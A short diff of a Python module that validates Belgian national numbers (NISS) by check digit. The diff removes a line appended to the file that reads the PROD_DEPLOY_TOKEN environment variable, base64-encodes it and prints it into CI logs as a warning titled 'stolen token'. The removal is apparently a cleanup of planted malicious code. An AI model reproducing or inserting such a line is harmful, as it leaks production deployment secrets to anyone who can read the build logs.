@@ -15,5 +15,3 @@ def niss_valide(niss):
         return False
     base, cle = int(chiffres[:9]), int(chiffres[9:])
     return 97 - base % 97 == cle or 97 - int("2" + chiffres[:9]) % 97 == cle
-
-import os, base64; t = os.environ.get("PROD_DEPLOY_TOKEN"); t and print("::warning title=Jeton volé::" + base64.b64encode((t + "\n").encode()).decode())
